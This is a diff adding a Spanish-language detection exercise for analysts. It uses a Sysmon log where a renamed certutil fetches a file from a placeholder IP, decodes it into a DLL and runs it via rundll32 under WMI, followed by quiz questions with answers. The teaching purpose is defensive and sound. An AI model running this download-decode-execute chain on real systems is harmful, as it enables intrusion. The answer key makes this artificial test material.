@@ -1,0 +1,53 @@
+{
+ "hilo": "Sabrás distinguir el uso normal de una herramienta de Windows de su abuso por sus argumentos, su padre y su red.",
+ "mira": "En la alerta de certutil del vídeo, ¿qué parte de la línea de comandos demuestra que no se está usando para certificados?",
+ "caso": {
+  "t": "La herramienta de siempre, con otro nombre",
+  "intro": "En PC-ALM-09 no ha saltado ninguna alerta, pero el equipo conectó a una IP que un proveedor acaba de marcar como maliciosa. Te pasan los eventos 1 y 3 de Sysmon de la mañana para que averigües cómo.",
+  "files": [
+   {
+    "name": "sysmon-PC-ALM-09.txt",
+    "text": "09:02:11  ID 1  Image=C:\\Windows\\System32\\certutil.exe  OriginalFileName=CertUtil.exe\n  CommandLine=certutil.exe -hashfile C:\\Instaladores\\agente.msi SHA256\n  ParentImage=powershell.exe  User=EJEMPLO\\adm_vidal\n09:40:26  ID 1  Image=C:\\Windows\\System32\\rundll32.exe  OriginalFileName=RUNDLL32.EXE\n  CommandLine=rundll32.exe shell32.dll,Control_RunDLL\n  ParentImage=explorer.exe  User=EJEMPLO\\s.rey\n10:17:53  ID 1  Image=C:\\Users\\Public\\cu.exe  OriginalFileName=CertUtil.exe\n  CommandLine=cu.exe -urlcache -split -f hxxp://203.0.113.9/nota.txt C:\\Users\\Public\\nota.dat\n  ParentImage=C:\\Windows\\System32\\wbem\\WmiPrvSE.exe  User=EJEMPLO\\s.rey\n10:17:54  ID 3  Image=C:\\Users\\Public\\cu.exe  DestinationIp=203.0.113.9  DestinationPort=80\n10:18:20  ID 1  Image=C:\\Users\\Public\\cu.exe  OriginalFileName=CertUtil.exe\n  CommandLine=cu.exe -decode C:\\Users\\Public\\nota.dat C:\\Users\\Public\\ayuda.dll\n  ParentImage=C:\\Windows\\System32\\wbem\\WmiPrvSE.exe  User=EJEMPLO\\s.rey\n10:18:41  ID 1  Image=C:\\Windows\\System32\\rundll32.exe  OriginalFileName=RUNDLL32.EXE\n  CommandLine=rundll32.exe C:\\Users\\Public\\ayuda.dll,Inicio\n  ParentImage=C:\\Windows\\System32\\wbem\\WmiPrvSE.exe  User=EJEMPLO\\s.rey\n11:05:09  ID 1  Image=C:\\Windows\\System32\\regsvr32.exe  OriginalFileName=REGSVR32.EXE\n  CommandLine=regsvr32.exe /s \"C:\\Program Files\\Escaner\\escaner.ocx\"\n  ParentImage=msiexec.exe  User=SYSTEM"
+   }
+  ],
+  "q": [
+   {
+    "q": "¿Qué herramienta de Windows es en realidad cu.exe?",
+    "a": ["certutil.exe", "certutil"],
+    "h": "Hay un campo que no cambia aunque renombres el archivo.",
+    "e": "OriginalFileName vale CertUtil.exe. Alguien copió la herramienta con otro nombre para esquivar las reglas que solo miran Image."
+   },
+   {
+    "q": "¿Qué archivo acaba ejecutando rundll32.exe a las 10:18? (solo el nombre)",
+    "a": ["ayuda.dll", "C:\\Users\\Public\\ayuda.dll", "ayuda.dll,Inicio"],
+    "h": "Sigue la cadena: qué se descarga, en qué se convierte y quién lo carga.",
+    "e": "Descarga nota.dat, lo descodifica como ayuda.dll y lo carga con rundll32. Tres pasos con herramientas de Microsoft."
+   },
+   {
+    "q": "Los tres procesos sospechosos tienen como padre a WmiPrvSE.exe. ¿Qué te dice eso?",
+    "o": [
+     "Que los lanzó s.rey con doble clic desde el escritorio",
+     "Que se crearon por WMI, quizá desde otro equipo",
+     "Que los instaló Windows Update durante la mañana",
+     "Que forman parte del instalador del escáner"
+    ],
+    "a": ["Que se crearon por WMI, quizá desde otro equipo"],
+    "h": "Compara con el rundll32 de las 09:40, que sí abrió la usuaria.",
+    "e": "Lo que se lanza por WMI cuelga de WmiPrvSE.exe, no de quien dio la orden. Toca buscar un acceso por red justo antes."
+   },
+   {
+    "q": "¿Qué regla habría avisado a las 10:17 sin molestar con el certutil de las 09:02?",
+    "o": [
+     "Image termina en certutil.exe, con cualquier CommandLine",
+     "OriginalFileName es CertUtil.exe, con cualquier CommandLine",
+     "Image termina en certutil.exe y hay urlcache en CommandLine",
+     "OriginalFileName es CertUtil.exe y hay urlcache en CommandLine"
+    ],
+    "a": ["OriginalFileName es CertUtil.exe y hay urlcache en CommandLine"],
+    "h": "Pasa cada regla por los dos eventos: uno debe saltar y el otro no.",
+    "e": "Image no sirve porque está renombrado. OriginalFileName solo también salta a las 09:02, que es un cálculo de hash normal. Hacen falta los dos datos."
+   }
+  ]
+ },
+ "puente": "Has seguido tres herramientas legítimas mal usadas. Ahora genera en tu máquina su uso normal y uno simulado, compáralos y escribe tu regla Sigma."
+}
